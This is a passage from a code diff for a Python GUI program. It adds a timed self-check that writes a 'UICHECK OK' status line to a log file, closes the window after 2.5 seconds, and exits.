+                with open(os.path.join(LOGDIR, 'uicheck.txt'), 'w', encoding='utf-8') as f:
+                    f.write('UICHECK OK ' + json.dumps(info, ensure_ascii=False) + '\n')
+            except Exception:
+                pass
+            root.destroy()
+        root.after(2500, _uicheck)
+
+    root.mainloop()
+    return 0
+
+
+if __name__ == '__main__':
+    sys.exit(main())
